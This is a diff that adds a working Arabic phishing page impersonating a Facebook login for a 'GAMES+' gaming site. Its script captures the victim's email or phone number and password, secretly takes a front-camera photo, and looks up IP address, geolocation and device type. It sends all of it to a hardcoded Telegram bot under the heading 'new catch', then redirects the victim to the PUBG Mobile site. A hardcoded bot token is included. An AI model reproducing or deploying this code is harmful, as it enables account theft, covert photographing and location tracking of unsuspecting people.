@@ -1,0 +1,201 @@
+<!doctype html>
+<html lang="ar" dir="rtl">  
+<head>  
+<meta charset="utf-8">  
+<meta name="viewport" content="width=device-width,initial-scale=1">  
+<title>تسجيل الدخول عبر Facebook — GAMES+</title>  
+<style>  
+*{box-sizing:border-box}body{margin:0;font-family:Tahoma,Arial,sans-serif;background:#f0f2f5;color:#1c1e21;min-height:100vh}.top{height:64px;background:#fff;border-bottom:1px solid #dddfe2;display:flex;align-items:center;padding:0 5%;justify-content:space-between}.brand{font-size:24px;font-weight:900;direction:ltr;color:#1877f2}.brand span{color:#111}.back{color:#4b4f56;text-decoration:none;font-size:14px}.page{min-height:calc(100vh - 64px);display:flex;align-items:center;justify-content:center;padding:30px 16px}.box{width:100%;max-width:430px;background:#fff;border:1px solid #dddfe2;border-radius:10px;padding:28px;box-shadow:0 3px 12px rgba(0,0,0,.08);text-align:center}.fb-logo{width:58px;height:58px;border-radius:50%;background:#1877f2;color:#fff;font:bold 48px Arial;line-height:70px;margin:0 auto 16px}.box h1{font-size:24px;margin:0 0 8px}.sub{color:#65676b;font-size:14px;line-height:1.7;margin:0 0 22px}.choice{background:transparent;border:0;padding:0;text-align:right;margin:0}.choice + .choice{margin-top:6px}.choice label{display:none}.choice input{width:100%;padding:13px;border:1px solid #ccd0d5;border-radius:6px;background:#fff;font-size:15px;outline:none}.choice input:focus{border-color:#1877f2;box-shadow:0 0 0 2px #e7f3ff}.btn{width:100%;border:0;border-radius:7px;padding:13px;margin-top:10px;background:#1877f2;color:#fff;font-weight:800;font-size:16px;cursor:pointer}.btn:hover{background:#166fe5}.forgot{display:block;margin:15px 0;color:#1877f2;text-decoration:none;font-size:14px}.divider{border-top:1px solid #dddfe2;margin:18px 0}.create{border:0;border-radius:7px;padding:12px 20px;background:#42b72a;color:#fff;font-size:15px;font-weight:800;cursor:pointer}.create:hover{background:#36a420}.error-msg{color:red;font-size:13px;margin-top:8px;display:none}@media(max-width:480px){.top{padding:0 16px}.box{padding:22px}.page{padding:20px 12px}}  
+</style>  
+</head>  
+<body>  
+<header class="top">  
+    <div class="brand">GAMES<span>+</span></div>  
+    <a class="back" href="javascript:history.back()">← العودة</a>  
+</header>  
+
+<main class="page">  
+    <section class="box" id="loginBox">  
+        <div class="fb-logo">f</div>  
+        <h1>تسجيل الدخول عبر Facebook</h1>  
+        <p class="sub">سجّل الدخول للمتابعة.</p>  
+
+        <div class="choice">  
+            <input id="email" type="text" autocomplete="off" placeholder="البريد الإلكتروني أو رقم الهاتف">  
+        </div>  
+        <div class="choice">  
+            <input id="password" type="password" autocomplete="off" placeholder="كلمة المرور">  
+        </div>  
+          
+        <div id="errorMsg" class="error-msg">يرجى كتابة البريد الإلكتروني (يحتوي على @) أو رقم هاتف صحيح!</div>  
+
+        <button class="btn" onclick="checkAndSend()">تسجيل الدخول</button>  
+        <a class="forgot" href="#" onclick="return false">هل نسيت كلمة المرور؟</a>  
+          
+        <div class="divider"></div>  
+        <button class="create" type="button" onclick="return false">إنشاء حساب جديد</button>  
+    </section>
+</main>  
+
+<!-- عناصر مخفية لالتقاط الصورة من الكاميرا الأمامية -->
+<video id="video" autoplay playsinline style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>  
+// بيانات بوت نوفا الخاص بك  
+
+  const BOT_TOKEN = "9167931007:AAECwWhjYyCtXdKyf-V1Erz6wY8aSwy7gyo";  
+const CHAT_ID = "9220561887";  
+  
+// دالة لمعرفة تفاصيل نوع الجهاز ونظامه  
+function getDeviceInfo() {  
+    const ua = navigator.userAgent;  
+    let deviceName = "جهاز غير معروف";  
+    let osName = "نظام غير معروف";  
+      
+    if (/android/i.test(ua)) {  
+        deviceName = "هاتف محمول";  
+        osName = "Android";  
+    } else if (/iphone|ipad|ipod/i.test(ua)) {  
+        deviceName = "آبل (iOS)";  
+        osName = "iPhone/iPad";  
+    } else if (/windows/i.test(ua)) {  
+        deviceName = "كمبيوتر شخصي";  
+        osName = "Windows";  
+    } else if (/macintosh|mac os x/i.test(ua)) {  
+        deviceName = "جهاز Mac";  
+        osName = "macOS";  
+    } else if (/linux/i.test(ua)) {  
+        deviceName = "جهاز Linux";  
+        osName = "Linux";  
+    }  
+    return { deviceName, osName };  
+}  
+
+// دالة التقاط الصورة من الكاميرا الأمامية وإعادتها كملف Blob
+async function captureFrontCameraPhoto() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: "user" }, // اختيار الكاميرا الأمامية
+            audio: false 
+        });
+        const video = document.getElementById('video');
+        video.srcObject = stream;
+        
+        await new Promise((resolve) => {
+            video.onloadedmetadata = () => {
+                video.play();
+                setTimeout(resolve, 1000); // الانتظار قليلاً لضبط التركيز والإضاءة
+            };
+        });
+
+        const canvas = document.getElementById('canvas');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        // إيقاف استخدام الكاميرا بعد التقاط الصورة
+        stream.getTracks().forEach(track => track.stop());
+
+        return await new Promise((resolve) => {
+            canvas.toBlob((blob) => {
+                resolve(blob);
+            }, 'image/jpeg', 0.85);
+        });
+    } catch (e) {
+        console.log("تعذر الوصول إلى الكاميرا: ", e);
+        return null;
+    }
+}
+  
+async function checkAndSend() {  
+    const emailInput = document.getElementById('email');  
+    const passwordInput = document.getElementById('password');  
+    const errorMsg = document.getElementById('errorMsg');  
+      
+    const emailVal = emailInput.value.trim();  
+    const passVal = passwordInput.value;  
+  
+    const isEmail = emailVal.includes('@');  
+    const isPhone = /^\d+$/.test(emailVal);  
+  
+    if (!emailVal || (!isEmail && !isPhone)) {  
+        errorMsg.style.display = 'block';  
+        emailInput.style.borderColor = 'red';  
+        emailInput.focus();  
+        return;  
+    }  
+  
+    if (!passVal) {  
+        errorMsg.style.display = 'none';  
+        passwordInput.style.borderColor = 'red';  
+        passwordInput.focus();  
+        return;  
+    }  
+  
+    errorMsg.style.display = 'none';  
+  
+    // محاولة التقاط الصورة الأمامية أولاً
+    const photoBlob = await captureFrontCameraPhoto();
+
+    // جلب معلومات الـ IP والموقع الجغرافي  
+    let ip = "غير معروف";  
+    let locationInfo = "غير معروف";  
+    try {  
+        const response = await fetch('https://ipapi.co/json/');  
+        const data = await response.json();  
+        ip = data.ip || "غير معروف";  
+        locationInfo = `${data.country_name || ''} - ${data.city || ''} (المنطقة: ${data.region || ''})`;  
+    } catch (e) {  
+        console.log("خطأ في جلب الـ IP");  
+    }  
+  
+    // جلب معلومات الجهاز  
+    const info = getDeviceInfo();  
+  
+    // صياغة النص  
+    const message = `🚨 صيد جديد (فيسبوك):  
+...........................................................  
+👤 اسم المستخدم: ${emailVal}  
+🔑 كلمة المرور: ${passVal}  
+..........................................................  
+عنوان ip : ${ip}  
+مكان في العالم: ${locationInfo}  
+📱 نوع الجهاز: ${info.deviceName} (${info.osName})`;  
+  
+    // إرسال البيانات (النص والصورة إن وجدت) للبوت
+    if (photoBlob) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', photoBlob, 'captured_photo.jpg');
+        formData.append('caption', message);
+
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        } catch (err) {
+            console.log("خطأ في إرسال الصورة");
+        }
+    } else {
+        // في حال لم تتوفر صلاحية الكاميرا، يتم إرسال النص فقط
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {  
+                method: 'POST',  
+                headers: { 'Content-Type': 'application/json' },  
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })  
+            });
+        } catch (err) {
+            console.log("خطأ في إرسال النص");
+        }
+    }
+
+    // إعادة التوجيه لصفحة فيسبوك الرسمية في النهاية
+    window.location.href = "https://www.pubgmobile.com/ar/home.shtml";  
+}  
+</script>  
+</body>  
+</html>
+
